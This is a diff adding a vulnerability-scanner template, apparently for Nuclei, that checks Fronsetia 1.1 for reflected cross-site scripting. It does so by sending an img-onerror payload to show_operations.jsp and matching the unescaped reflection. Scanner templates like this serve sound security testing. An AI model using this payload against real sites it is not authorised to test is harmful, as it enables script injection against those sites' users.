@@ -1,0 +1,20 @@
+id: fronsetiav-xss
+info:
+  name: Fronsetiav1.1 - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - fronsetia
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/show_operations.jsp?Fronsetia_WSDL=%22%3E%3Cimg%2Bsrc%3Dx%20onerror%3Dalert(document.domain)%3E'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "\"><img src=x onerror=alert(document.domain)> </title>")
+    - contains(content_type, "text/html")
+    - status_code == 200
+    condition: and
